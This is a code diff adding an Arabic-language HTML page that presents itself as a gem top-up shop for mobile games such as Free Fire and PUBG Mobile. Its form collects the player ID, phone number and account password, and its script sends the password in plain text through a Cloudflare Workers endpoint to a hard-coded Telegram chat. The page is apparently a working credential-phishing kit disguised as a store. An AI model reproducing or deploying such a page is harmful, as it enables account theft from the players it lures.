@@ -1,0 +1,767 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>متجر الجواهر - شحن فوري وآمن</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+  <style>
+    :root {
+      --bg: #070b14;
+      --card: #0f172a;
+      --card-2: #111c33;
+      --border: #1e293b;
+      --text: #f8fafc;
+      --muted: #94a3b8;
+      --cyan: #06b6d4;
+      --blue: #3b82f6;
+      --green: #10b981;
+      --amber: #f59e0b;
+      --rose: #f43f5e;
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      font-family: 'Cairo', system-ui, -apple-system, sans-serif;
+      background-color: var(--bg);
+      color: var(--text);
+      background-image:
+        radial-gradient(circle at 15% 10%, rgba(6, 182, 212, 0.16), transparent 40%),
+        radial-gradient(circle at 85% 30%, rgba(59, 130, 246, 0.16), transparent 40%);
+      background-attachment: fixed;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Toast */
+    #toast {
+      position: fixed;
+      top: 18px;
+      left: 50%;
+      transform: translate(-50%, -140px);
+      opacity: 0;
+      pointer-events: none;
+      transition: all 0.3s ease;
+      z-index: 60;
+      width: 92%;
+      max-width: 440px;
+    }
+    #toast.show {
+      transform: translate(-50%, 0);
+      opacity: 1;
+    }
+    .toast-box {
+      background: rgba(15, 23, 42, 0.96);
+      border: 1px solid rgba(6, 182, 212, 0.45);
+      border-radius: 16px;
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      box-shadow: 0 18px 40px rgba(0, 0, 0, 0.5);
+    }
+    .toast-box.ok { border-color: rgba(16, 185, 129, 0.55); }
+    .toast-box.err { border-color: rgba(244, 63, 94, 0.55); }
+    .toast-icon {
+      width: 32px;
+      height: 32px;
+      border-radius: 999px;
+      display: grid;
+      place-items: center;
+      flex-shrink: 0;
+      background: rgba(6, 182, 212, 0.18);
+      color: #67e8f9;
+    }
+    .toast-box.ok .toast-icon { background: rgba(16, 185, 129, 0.2); color: #6ee7b7; }
+    .toast-box.err .toast-icon { background: rgba(244, 63, 94, 0.2); color: #fda4af; }
+    #toast-message { margin: 0; font-size: 13.5px; font-weight: 700; }
+
+    /* Header */
+    header {
+      position: sticky;
+      top: 0;
+      z-index: 40;
+      background: rgba(2, 6, 23, 0.88);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid rgba(30, 41, 59, 0.85);
+    }
+    .header-inner {
+      max-width: 980px;
+      margin: 0 auto;
+      padding: 0 16px;
+      height: 64px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      text-decoration: none;
+      color: inherit;
+    }
+    .brand-logo {
+      width: 40px;
+      height: 40px;
+      border-radius: 12px;
+      background: linear-gradient(135deg, var(--cyan), var(--blue));
+      display: grid;
+      place-items: center;
+      color: #fff;
+      font-size: 18px;
+      box-shadow: 0 8px 20px rgba(6, 182, 212, 0.25);
+    }
+    .brand h1 { margin: 0; font-size: 17px; font-weight: 800; line-height: 1.2; }
+    .brand span { font-size: 11px; color: #67e8f9; display: block; }
+    .tg-btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      text-decoration: none;
+      background: rgba(14, 165, 233, 0.16);
+      border: 1px solid rgba(56, 189, 248, 0.45);
+      color: #bae6fd;
+      padding: 8px 14px;
+      border-radius: 12px;
+      font-size: 13px;
+      font-weight: 700;
+    }
+
+    /* Main */
+    main {
+      flex: 1;
+      max-width: 980px;
+      width: 100%;
+      margin: 0 auto;
+      padding: 24px 16px 36px;
+      display: flex;
+      flex-direction: column;
+      gap: 20px;
+    }
+
+    .hero {
+      border-radius: 24px;
+      padding: 24px;
+      background: linear-gradient(135deg, rgba(15, 23, 42, 0.96), rgba(8, 51, 68, 0.55));
+      border: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 20px;
+    }
+    .badge-live {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      padding: 4px 12px;
+      border-radius: 999px;
+      font-size: 12px;
+      font-weight: 700;
+      background: rgba(16, 185, 129, 0.15);
+      border: 1px solid rgba(16, 185, 129, 0.35);
+      color: #6ee7b7;
+    }
+    .dot {
+      width: 8px;
+      height: 8px;
+      border-radius: 999px;
+      background: #34d399;
+    }
+    .hero h2 { margin: 10px 0 8px; font-size: 26px; font-weight: 800; }
+    .hero h2 span { color: #22d3ee; }
+    .hero p { margin: 0; color: var(--muted); font-size: 14px; line-height: 1.7; max-width: 580px; }
+    .hero-gem {
+      width: 74px;
+      height: 74px;
+      border-radius: 20px;
+      background: rgba(6, 182, 212, 0.14);
+      border: 1px solid rgba(34, 211, 238, 0.35);
+      display: grid;
+      place-items: center;
+      color: #67e8f9;
+      font-size: 34px;
+      flex-shrink: 0;
+    }
+
+    .card {
+      background: rgba(15, 23, 42, 0.92);
+      border: 1px solid var(--border);
+      border-radius: 20px;
+      padding: 20px;
+    }
+    .step-head {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 16px;
+    }
+    .step-num {
+      width: 32px;
+      height: 32px;
+      border-radius: 10px;
+      background: rgba(6, 182, 212, 0.18);
+      color: #67e8f9;
+      font-weight: 800;
+      display: grid;
+      place-items: center;
+      font-size: 14px;
+      flex-shrink: 0;
+    }
+    .step-title { margin: 0; font-size: 17px; font-weight: 800; }
+    .step-sub { margin: 2px 0 0; font-size: 12px; color: var(--muted); }
+
+    .fields-grid {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 14px;
+    }
+    .field label {
+      display: block;
+      font-size: 12.5px;
+      font-weight: 700;
+      color: #cbd5e1;
+      margin-bottom: 6px;
+    }
+    .field input,
+    .field select {
+      width: 100%;
+      background: #09101d;
+      color: var(--text);
+      border: 1px solid #334155;
+      border-radius: 12px;
+      padding: 11px 13px;
+      font-family: inherit;
+      font-size: 14px;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+    .phone-row {
+      display: grid;
+      grid-template-columns: 155px 1fr;
+      gap: 8px;
+      direction: ltr;
+    }
+    .phone-row select,
+    .phone-row input {
+      text-align: left;
+    }
+    .field-hint {
+      display: block;
+      margin-top: 5px;
+      font-size: 11.5px;
+      color: var(--muted);
+    }
+    .field input::placeholder { color: #64748b; }
+    .field input:focus,
+    .field select:focus {
+      border-color: var(--cyan);
+      box-shadow: 0 0 0 3px rgba(6, 182, 212, 0.16);
+    }
+
+    /* Packages */
+    .packages-grid {
+      display: grid;
+      grid-template-columns: repeat(3, minmax(0, 1fr));
+      gap: 12px;
+    }
+    .package-card {
+      position: relative;
+      text-align: right;
+      border-radius: 16px;
+      border: 1px solid #1e293b;
+      background: rgba(9, 16, 29, 0.9);
+      padding: 14px;
+      cursor: pointer;
+      color: var(--text);
+      font-family: inherit;
+      transition: all 0.2s ease;
+    }
+    .package-card:hover { border-color: rgba(6, 182, 212, 0.65); }
+    .package-card.selected-card {
+      border-color: var(--cyan);
+      background: linear-gradient(145deg, rgba(6, 182, 212, 0.18), rgba(15, 23, 42, 0.98));
+      box-shadow: 0 0 20px rgba(6, 182, 212, 0.24);
+    }
+    .check-badge {
+      position: absolute;
+      top: 10px;
+      left: 10px;
+      width: 22px;
+      height: 22px;
+      border-radius: 999px;
+      background: var(--cyan);
+      color: #041018;
+      display: grid;
+      place-items: center;
+      font-size: 11px;
+      opacity: 0;
+      transform: scale(0.75);
+      transition: all 0.2s ease;
+    }
+    .package-card.selected-card .check-badge {
+      opacity: 1;
+      transform: scale(1);
+    }
+    .popular-tag {
+      display: inline-block;
+      font-size: 10px;
+      font-weight: 800;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: rgba(6, 182, 212, 0.18);
+      color: #67e8f9;
+      margin-bottom: 6px;
+    }
+    .pkg-amount {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 17px;
+      font-weight: 800;
+    }
+    .pkg-bonus { font-size: 12px; color: #67e8f9; }
+
+    /* Summary */
+    .summary-card {
+      background: linear-gradient(145deg, rgba(15, 23, 42, 0.96), rgba(12, 26, 46, 0.96));
+      border: 1px solid rgba(6, 182, 212, 0.35);
+      border-radius: 20px;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+    .summary-top {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .summary-top h3 { margin: 0; font-size: 18px; font-weight: 800; }
+    .status-pill {
+      font-size: 12px;
+      font-weight: 800;
+      padding: 4px 12px;
+      border-radius: 999px;
+      border: 1px solid rgba(245, 158, 11, 0.35);
+      background: rgba(245, 158, 11, 0.15);
+      color: #fcd34d;
+    }
+    .status-pill.ready {
+      border-color: rgba(16, 185, 129, 0.4);
+      background: rgba(16, 185, 129, 0.16);
+      color: #6ee7b7;
+    }
+    .summary-rows {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      font-size: 14px;
+    }
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+    }
+    .summary-row span:first-child { color: var(--muted); }
+    .val-pending { color: #fcd34d; font-weight: 700; }
+    .val-ok { color: #fff; font-weight: 700; }
+
+    .submit-btn {
+      width: 100%;
+      border: 0;
+      border-radius: 14px;
+      padding: 14px 18px;
+      background: linear-gradient(90deg, #0ea5e9, #06b6d4);
+      color: #041018;
+      font-family: inherit;
+      font-size: 16px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      cursor: pointer;
+      box-shadow: 0 12px 26px rgba(6, 182, 212, 0.25);
+    }
+    .submit-btn:disabled { opacity: 0.65; cursor: not-allowed; }
+
+    footer {
+      border-top: 1px solid rgba(30, 41, 59, 0.85);
+      padding: 18px;
+      text-align: center;
+      font-size: 12px;
+      color: #64748b;
+    }
+
+    @media (max-width: 680px) {
+      .hero { flex-direction: column; align-items: flex-start; }
+      .fields-grid { grid-template-columns: 1fr; }
+      .packages-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+      .phone-row { grid-template-columns: 135px 1fr; }
+    }
+  </style>
+</head>
+<body>
+
+  <div id="toast">
+    <div id="toast-box" class="toast-box">
+      <div id="toast-icon" class="toast-icon"><i class="fa-solid fa-circle-info"></i></div>
+      <p id="toast-message"></p>
+    </div>
+  </div>
+
+  <header>
+    <div class="header-inner">
+      <a href="#" class="brand">
+        <div class="brand-logo"><i class="fa-regular fa-gem"></i></div>
+        <div>
+          <h1>متجر الجواهر</h1>
+          <span>شحن فوري • إشعارات تيليجرام</span>
+        </div>
+      </a>
+      <a id="header-telegram-btn" href="https://t.me/fes_gems_order_bot" target="_blank" rel="noopener" class="tg-btn">
+        <i class="fa-brands fa-telegram"></i>
+        <span>بوت الطلبات</span>
+      </a>
+    </div>
+  </header>
+
+  <main>
+    <section class="hero">
+      <div>
+        <div class="badge-live"><span class="dot"></span> متاح الآن • إرسال مباشر إلى تيليجرام</div>
+        <h2>اشحن جواهرك بكل <span>سرعة وأمان</span></h2>
+        <p>اختر اللعبة، أدخل معرف اللاعب (ID) ورقم الهاتف وكلمة المرور، حدد عدد الجواهر، وسيصلك طلبك فوراً إلى بوت تيليجرام.</p>
+      </div>
+      <div class="hero-gem"><i class="fa-regular fa-gem"></i></div>
+    </section>
+
+    <section class="card">
+      <div class="step-head">
+        <span class="step-num">1</span>
+        <div>
+          <h3 class="step-title">بيانات اللاعب والتواصل</h3>
+          <p class="step-sub">تأكد من صحة المعرف ورقم الهاتف وكلمة المرور قبل الإرسال</p>
+        </div>
+      </div>
+
+      <div class="fields-grid">
+        <div class="field">
+          <label for="game-select">اللعبة / السيرفر</label>
+          <select id="game-select">
+            <option value="Free Fire (الشرق الأوسط MENA)">Free Fire (الشرق الأوسط MENA)</option>
+            <option value="Free Fire (العالمي)">Free Fire (العالمي)</option>
+            <option value="PUBG Mobile">PUBG Mobile</option>
+            <option value="Mobile Legends">Mobile Legends</option>
+          </select>
+        </div>
+
+        <div class="field">
+          <label for="player-id">معرف اللاعب (Player ID)</label>
+          <input id="player-id" type="text" inputmode="numeric" placeholder="مثال: 1234567890" />
+        </div>
+
+        <div class="field">
+          <label for="phone-number">رقم الهاتف للتواصل</label>
+          <div class="phone-row">
+            <select id="country-code" aria-label="رمز الدولة">
+              <option value="MA" data-dial="+212" data-digits="10" selected>🇲🇦 +212 (المغرب)</option>
+              <option value="DZ" data-dial="+213" data-digits="10">🇩🇿 +213 (الجزائر)</option>
+              <option value="TN" data-dial="+216" data-digits="8">🇹🇳 +216 (تونس)</option>
+              <option value="EG" data-dial="+20" data-digits="11">🇪🇬 +20 (مصر)</option>
+              <option value="SA" data-dial="+966" data-digits="9">🇸🇦 +966 (السعودية)</option>
+              <option value="AE" data-dial="+971" data-digits="9">🇦🇪 +971 (الإمارات)</option>
+              <option value="QA" data-dial="+974" data-digits="8">🇶🇦 +974 (قطر)</option>
+              <option value="KW" data-dial="+965" data-digits="8">🇰🇼 +965 (الكويت)</option>
+              <option value="JO" data-dial="+962" data-digits="9">🇯🇴 +962 (الأردن)</option>
+              <option value="IQ" data-dial="+964" data-digits="10">🇮🇶 +964 (العراق)</option>
+              <option value="FR" data-dial="+33" data-digits="9">🇫🇷 +33 (فرنسا)</option>
+              <option value="US" data-dial="+1" data-digits="10">🇺🇸 +1 (أمريكا)</option>
+            </select>
+            <input id="phone-number" type="tel" inputmode="numeric" maxlength="10" placeholder="06XXXXXXXX" />
+          </div>
+          <small id="phone-hint" class="field-hint">المطلوب: 10 أرقام كحد أقصى (0 / 10)</small>
+        </div>
+
+        <div class="field">
+          <label for="password">كلمة المرور</label>
+          <input id="password" type="password" minlength="8" placeholder="كلمة المرور الخاصة بحسابك" />
+          <small id="password-hint" class="field-hint">الحد الأدنى: 8 خانات</small>
+        </div>
+      </div>
+    </section>
+
+    <section class="card">
+      <div class="step-head">
+        <span class="step-num">2</span>
+        <div>
+          <h3 class="step-title">اختيار الجواهر</h3>
+          <p class="step-sub">اختر عدد الجواهر المطلوب</p>
+        </div>
+      </div>
+      <div id="packages-grid" class="packages-grid"></div>
+    </section>
+
+    <section class="summary-card">
+      <div class="summary-top">
+        <h3>ملخص الطلب</h3>
+        <span id="summary-badge" class="status-pill">غير مكتمل</span>
+      </div>
+
+      <div class="summary-rows">
+        <div class="summary-row"><span>اللعبة:</span><span id="summary-game" class="val-ok">Free Fire (الشرق الأوسط MENA)</span></div>
+        <div class="summary-row"><span>Player ID:</span><span id="summary-id" class="val-pending">لم يُدخل بعد</span></div>
+        <div class="summary-row"><span>رقم الهاتف:</span><span id="summary-phone" class="val-pending">لم يُدخل بعد</span></div>
+        <div class="summary-row"><span>كلمة المرور:</span><span id="summary-password" class="val-pending">لم تُدخل بعد</span></div>
+        <div class="summary-row"><span>الجواهر:</span><span id="summary-package" class="val-pending">لم تُحدد بعد</span></div>
+      </div>
+
+      <button id="submit-order-btn" type="button" class="submit-btn">
+        <i class="fa-brands fa-telegram"></i>
+        <span>إرسال الطلب إلى تيليجرام</span>
+      </button>
+    </section>
+  </main>
+
+  <footer>
+    © <span id="year"></span> متجر الجواهر — جميع الحقوق محفوظة
+  </footer>
+
+  <script>
+    const WORKER_URL = "https://lucky-haze-42ee.animemohamed930.workers.dev";
+    const TELEGRAM_CHAT_ID = "6734652252";
+
+    const packages = [
+      { id: 'p1', amount: '100', bonus: '+10', popular: false },
+      { id: 'p2', amount: '310', bonus: '+31', popular: true },
+      { id: 'p3', amount: '520', bonus: '+52', popular: false },
+      { id: 'p4', amount: '1060', bonus: '+106', popular: true },
+      { id: 'p5', amount: '2180', bonus: '+218', popular: false },
+      { id: 'p6', amount: '5600', bonus: '+560', popular: false }
+    ];
+
+    const state = {
+      game: 'Free Fire (الشرق الأوسط MENA)',
+      countryDial: '+212',
+      phoneDigits: 10,
+      playerId: '',
+      phone: '',
+      password: '',
+      selectedPackage: null
+    };
+
+    const toastEl = document.getElementById('toast');
+    const toastBox = document.getElementById('toast-box');
+    const toastIcon = document.getElementById('toast-icon');
+    const toastMsg = document.getElementById('toast-message');
+    let toastTimer = null;
+
+    function showToast(message, isSuccess = false) {
+      toastMsg.textContent = message;
+      toastBox.className = 'toast-box ' + (isSuccess ? 'ok' : 'err');
+      toastIcon.innerHTML = isSuccess
+        ? '<i class="fa-solid fa-circle-check"></i>'
+        : '<i class="fa-solid fa-circle-exclamation"></i>';
+      toastEl.classList.add('show');
+      clearTimeout(toastTimer);
+      toastTimer = setTimeout(() => toastEl.classList.remove('show'), 3600);
+    }
+
+    function syncCountryRules() {
+      const select = document.getElementById('country-code');
+      const opt = select.options[select.selectedIndex];
+      state.countryDial = opt.dataset.dial;
+      state.phoneDigits = Number(opt.dataset.digits);
+
+      const phoneInput = document.getElementById('phone-number');
+      phoneInput.maxLength = state.phoneDigits;
+      phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, state.phoneDigits);
+      state.phone = phoneInput.value;
+
+      updatePhoneHint();
+      updateSummary();
+    }
+
+    function updatePhoneHint() {
+      const hint = document.getElementById('phone-hint');
+      hint.textContent = `المطلوب: ${state.phoneDigits} أرقام كحد أقصى (${state.phone.length} / ${state.phoneDigits})`;
+    }
+
+    function updatePasswordHint() {
+      const hint = document.getElementById('password-hint');
+      const len = state.password.length;
+      hint.textContent = len >= 8
+        ? `ممتاز (${len} خانات)`
+        : `الحد الأدنى: 8 خانات (${len} / 8)`;
+    }
+
+    function renderPackages() {
+      const grid = document.getElementById('packages-grid');
+      grid.innerHTML = packages.map(pkg => `
+        <button type="button" data-id="${pkg.id}" class="package-card">
+          <span class="check-badge"><i class="fa-solid fa-check"></i></span>
+          ${pkg.popular ? '<span class="popular-tag">الأكثر طلباً</span>' : ''}
+          <div class="pkg-amount">
+            <span>💎</span>
+            <span>${pkg.amount}</span>
+            <span class="pkg-bonus">${pkg.bonus}</span>
+          </div>
+        </button>
+      `).join('');
+
+      document.querySelectorAll('.package-card').forEach(btn => {
+        btn.addEventListener('click', () => {
+          state.selectedPackage = packages.find(p => p.id === btn.dataset.id) || null;
+          document.querySelectorAll('.package-card').forEach(c => c.classList.remove('selected-card'));
+          btn.classList.add('selected-card');
+          updateSummary();
+        });
+      });
+    }
+
+    function setFieldSummary(id, value, masked = false) {
+      const el = document.getElementById(id);
+      if (value.trim()) {
+        el.textContent = masked ? '••••••••' : value.trim();
+        el.className = 'val-ok';
+      } else {
+        el.textContent = 'لم يُدخل بعد';
+        el.className = 'val-pending';
+      }
+    }
+
+    function updateSummary() {
+      document.getElementById('summary-game').textContent = state.game;
+      setFieldSummary('summary-id', state.playerId);
+      setFieldSummary('summary-phone', state.phone ? `${state.countryDial} ${state.phone}` : '');
+      setFieldSummary('summary-password', state.password, true);
+
+      const pkgEl = document.getElementById('summary-package');
+      if (state.selectedPackage) {
+        pkgEl.textContent = `💎 ${state.selectedPackage.amount} (${state.selectedPackage.bonus}) جوهرة`;
+        pkgEl.className = 'val-ok';
+      } else {
+        pkgEl.textContent = 'لم تُحدد بعد';
+        pkgEl.className = 'val-pending';
+      }
+
+      const badge = document.getElementById('summary-badge');
+      const complete =
+        state.playerId.trim().length >= 4 &&
+        state.phone.length === state.phoneDigits &&
+        state.password.length >= 8 &&
+        Boolean(state.selectedPackage);
+
+      badge.textContent = complete ? 'جاهز للإرسال' : 'غير مكتمل';
+      badge.className = complete ? 'status-pill ready' : 'status-pill';
+    }
+
+    document.getElementById('game-select').addEventListener('change', e => {
+      state.game = e.target.value;
+      updateSummary();
+    });
+    document.getElementById('country-code').addEventListener('change', syncCountryRules);
+    document.getElementById('player-id').addEventListener('input', e => {
+      e.target.value = e.target.value.replace(/\D/g, '');
+      state.playerId = e.target.value;
+      updateSummary();
+    });
+    document.getElementById('phone-number').addEventListener('input', e => {
+      e.target.value = e.target.value.replace(/\D/g, '').slice(0, state.phoneDigits);
+      state.phone = e.target.value;
+      updatePhoneHint();
+      updateSummary();
+    });
+    document.getElementById('password').addEventListener('input', e => {
+      state.password = e.target.value;
+      updatePasswordHint();
+      updateSummary();
+    });
+
+    const submitBtn = document.getElementById('submit-order-btn');
+    submitBtn.addEventListener('click', async () => {
+      const id = state.playerId.trim();
+      const phone = state.phone.trim();
+      const password = state.password;
+
+      if (!id || id.length < 4) {
+        showToast('المرجو إدخال معرف اللاعب (ID) بشكل صحيح.');
+        document.getElementById('player-id').focus();
+        return;
+      }
+      if (phone.length !== state.phoneDigits) {
+        showToast(`رقم الهاتف يجب أن يتكون من ${state.phoneDigits} أرقام بالضبط.`);
+        document.getElementById('phone-number').focus();
+        return;
+      }
+      if (password.length < 8) {
+        showToast('كلمة المرور يجب أن تحتوي على 8 أحرف أو أرقام على الأقل.');
+        document.getElementById('password').focus();
+        return;
+      }
+      if (!state.selectedPackage) {
+        showToast('المرجو اختيار عدد الجواهر.');
+        return;
+      }
+
+      const fullPhone = `${state.countryDial}${phone}`;
+      const text = [
+        'طلب شحن جواهر جديد',
+        '------------------------',
+        `اللعبة: ${state.game}`,
+        `Player ID: ${id}`,
+        `رقم الهاتف: ${fullPhone}`,
+        `كلمة المرور: ${password}`,
+        `الجواهر: 💎 ${state.selectedPackage.amount} (${state.selectedPackage.bonus}) جوهرة`,
+        `التاريخ: ${new Date().toLocaleString('ar-MA')}`
+      ].join('\n');
+
+      submitBtn.disabled = true;
+      submitBtn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> <span>جاري الإرسال...</span>';
+
+      try {
+        const res = await fetch(WORKER_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text })
+        });
+        const data = await res.json();
+        if (res.ok && data.ok) {
+          showToast('تم إرسال طلبك بنجاح إلى تيليجرام!', true);
+          document.getElementById('player-id').value = '';
+          document.getElementById('phone-number').value = '';
+          document.getElementById('password').value = '';
+          state.playerId = '';
+          state.phone = '';
+          state.password = '';
+          state.selectedPackage = null;
+          document.querySelectorAll('.package-card').forEach(c => c.classList.remove('selected-card'));
+          updatePhoneHint();
+          updatePasswordHint();
+          updateSummary();
+        } else {
+          showToast('تعذر الإرسال، تحقق من إعدادات البوت.');
+        }
+      } catch (err) {
+        showToast('حدث خطأ في الاتصال بالشبكة.');
+      } finally {
+        submitBtn.disabled = false;
+        submitBtn.innerHTML = '<i class="fa-brands fa-telegram"></i> <span>إرسال الطلب إلى تيليجرام</span>';
+      }
+    });
+
+    document.getElementById('year').textContent = new Date().getFullYear();
+    renderPackages();
+    syncCountryRules();
+    updatePasswordHint();
+  </script>
+</body>
+</html>
